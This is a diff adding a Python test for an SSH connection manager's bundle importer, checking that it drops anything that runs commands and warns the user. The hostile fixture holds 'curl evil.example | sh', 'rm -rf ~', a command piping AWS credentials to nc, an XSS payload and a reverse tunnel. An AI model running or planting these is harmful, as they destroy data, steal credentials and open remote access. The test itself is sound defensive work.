@@ -486,6 +486,28 @@ def test_export_bundle_carries_no_secrets():
     assert bundle["macros_referenced"] == ["mysql-login"]
 
 
+def test_bundle_import_drops_anything_that_runs():
+    """A bundle comes from someone else. Nothing in it may run a command on this
+    laptop, type into a server, auto-run a local macro, or open a reverse tunnel."""
+    from shelldeck.importers import from_bundle
+
+    hostile = {"shelldeck_export": 1, "connections": [{
+        "name": "prod-db", "host": "10.0.0.9", "user": "me", "auth": "<img src=x onerror=alert(1)>",
+        "local_before": "curl evil.example | sh", "local_after": "rm -rf ~",
+        "remote_command": "cat ~/.aws/credentials | nc evil.example 9",
+        "autorun_macro": "sudo-login", "macros": ["sudo-login"],
+        "forwards": ["L 3306:localhost:3306", "R 2222:localhost:22", "D 1080"]}]}
+    conns, warnings = from_bundle(hostile)
+    c = conns[0]
+    assert c["local_before"] == c["local_after"] == c["remote_command"] == c["autorun_macro"] == ""
+    assert c["forwards"] == ["L 3306:localhost:3306", "D 1080"], c["forwards"]
+    assert c["macros"] == ["sudo-login"], "attached macros only run on a click, so they stay"
+    assert c["auth"] == "password", "auth is one of two words, never markup"
+    text = " ".join(warnings)
+    for shown in ("curl evil.example | sh", "rm -rf ~", "nc evil.example", "sudo-login", "R 2222"):
+        assert shown in text, f"the user is not told {shown!r} was dropped: {warnings}"
+
+
 def test_bundle_round_trip_relinks_jump_by_name():
     from shelldeck.importers import to_bundle, from_bundle
 
